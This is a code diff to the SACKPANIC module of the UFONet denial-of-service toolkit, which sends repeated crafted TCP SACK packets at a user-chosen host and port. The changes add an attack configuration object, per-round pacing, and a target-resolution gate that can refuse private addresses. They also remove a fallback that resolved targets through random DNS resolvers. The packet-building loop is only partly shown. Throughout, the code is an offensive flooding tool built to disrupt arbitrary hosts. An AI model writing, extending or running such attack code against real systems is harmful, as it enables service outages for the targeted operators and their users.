@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 import sys, random
 try:
     from scapy.all import *
@@ -36,7 +37,8 @@ def _sack_option(offset):
     block = _SACK_LEFT + bytes([0x1a + (offset % 16)])
     return ("SAckOK", block * 2)
 
-def sackpanize(target, rounds):
+def sackpanize(target, rounds, cfg=None):
+    cfg = cfg if cfg is not None else AttackConfig()
     # parse the target like every other raw-socket mod does
     port = 80
     if target.startswith('http://'):
@@ -50,21 +52,14 @@ def sackpanize(target, rounds):
             target = host_part
             port = int(port_part)
     try:
-        ip = socket.gethostbyname(target)
-    except (OSError, socket.error):
-        try:
-            import dns.resolver
-            from core._dns_pool import random_resolvers
-            r = dns.resolver.Resolver()
-            r.nameservers = random_resolvers(2)
-            for a in r.resolve(target, "A"):
-                ip = str(a)
-                break
-        except Exception:
-            ip = target
+        ip = resolve_target_ip(target, allow_private=cfg.allow_private)
+    except AttackError as _gate:
+        print("[Error] [AI] [SACKPANIC] " + str(_gate))
+        return
     n = 0
     try:
         for x in range(0, int(rounds)):
+            cfg.pace()
             try:
                 n = n + 1
                 print("[Info] [AI] [SACKPANIC] Firing 'sack panic' ["+str(n)+"] -> [SHOCKING!]")
@@ -88,6 +83,7 @@ def sackpanize(target, rounds):
         print("[Error] [AI] [SACKPANIC] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class SACKPANIC(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] TCP Selective Acknowledgement PANIC (SACKPANIC) is ready to fire: [" , rounds, "panics ]")
-        sackpanize(target, rounds)
+        sackpanize(target, rounds, cfg)
